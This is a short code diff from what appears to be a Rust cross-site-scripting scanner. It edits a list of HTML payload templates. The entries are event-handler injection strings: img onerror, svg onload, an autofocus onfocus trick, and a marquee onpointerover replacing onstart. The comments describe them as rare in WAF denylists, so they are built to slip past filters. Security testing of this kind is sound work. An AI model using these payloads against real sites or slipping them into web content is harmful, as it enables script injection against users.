@@ -89,8 +89,8 @@ pub(crate) fn get_dynamic_xss_html_payloads() -> Vec<String> {
             // one bogus name with no attributes).
             "<img\x0Csrc=x\x0Conerror={JS}\x0Cclass={CLASS}>",
             "<svg\x0Conload={JS}\x0Cclass={CLASS}>",
-            // marquee with onstart (older browsers, rare in WAF denylists)
-            "<marquee onstart={JS} class={CLASS}>",
+            // rare in WAF denylists; Chrome has no event of its own for it any more
+            "<marquee onpointerover={JS} class={CLASS}>x",
             // Custom elements with tabindex+autofocus trick
             "<x-a onfocus={JS} tabindex=0 autofocus class={CLASS}>",
             // MathML context with onclick
